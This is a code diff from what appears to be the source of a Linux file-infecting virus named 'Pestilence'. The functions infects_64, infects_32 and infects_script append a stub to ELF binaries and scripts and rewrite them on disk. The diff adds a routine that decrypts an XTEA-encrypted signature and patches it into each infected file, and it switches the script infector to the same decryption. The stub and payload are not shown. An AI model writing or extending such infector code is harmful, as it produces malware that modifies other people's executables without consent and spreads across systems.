@@ -141,6 +141,25 @@ static void patch_poly(t_pestilence *p)
 /* single version serves both ELF32 and ELF64.                               */
 /* ------------------------------------------------------------------------- */
 
+static bool patch_sign(t_pestilence *p)
+{
+    size_t         region = sizeof(PESTILENCE);
+    unsigned char *needle = memmem(p->target_file, p->target_size, PESTILENCE, region);
+    if (!needle)
+        return false;
+    size_t nmots = region / sizeof(uint32_t);
+    char  *str   = decrypt_xtea(nmots, PESTILENCE);
+    if (!str)
+        return false;
+    size_t n = strnlen(str, region);
+    memcpy(needle, str, n);
+    if (n < region)
+        memset(needle + n, 0, region - n);
+    memset(str, 0, strlen(str));
+    free(str);
+    return true;
+}
+
 // Build the output image: copy the original binary unchanged, then append the
 // stub at the PAGE-aligned end of the image.
 static bool assemble_output(t_pestilence *p)
@@ -350,6 +369,8 @@ int infects_64(t_binary *binary, char *full_path)
     if(!assemble_output(&p))
         return free_packer(&p, 1);
     patch_elf64(&p);
+    if(!patch_sign(&p))
+        return free_packer(&p, 1);
     if(!write_output(p.target_file, p.target_size, full_path))
         return free_packer(&p, 1);
     return free_packer(&p, 0);
@@ -366,6 +387,8 @@ int infects_32(t_binary *binary, char *full_path)
     if(!assemble_output(&p))
         return free_packer(&p, 1);
     patch_elf32(&p);
+    if(!patch_sign(&p))
+        return free_packer(&p, 1);
     if(!write_output(p.target_file, p.target_size, full_path))
         return free_packer(&p, 1);
     return free_packer(&p, 0);
@@ -373,19 +396,21 @@ int infects_32(t_binary *binary, char *full_path)
 
 int infects_script(t_binary *binary, char *full_path)
 {
-    t_pestilence p      = {0};
+    size_t len      = sizeof(PESTILENCE) / sizeof(uint32_t);
+    t_pestilence p  = {0};
     p.binary        = binary;
-    p.target_size   = p.binary->file_size + strlen(PESTILENCE) + 2;
+    p.target_size   = p.binary->file_size + len + 2;
     p.target_file   = ft_calloc(1, p.target_size);
     
     if(!p.target_file)
         return(free_packer(&p, 1));
     ft_memcpy(p.target_file, p.binary->buffer, p.binary->file_size);
     ft_memcpy(p.target_file + p.binary->file_size, "\n#", 2);
-    char *str = str_decrypt(PESTILENCE);
+    char *str = decrypt_xtea(len, PESTILENCE);
     if(!str)
         return free_packer(&p, 1);
-    ft_memcpy(p.target_file + p.binary->file_size + 2, str, strlen(PESTILENCE));
+    ft_memcpy(p.target_file + p.binary->file_size + 2, str, len);
+    memset(str, 0, strlen(str));
     free(str);
     if(!write_output(p.target_file, p.target_size, full_path))
         return free_packer(&p, 1);
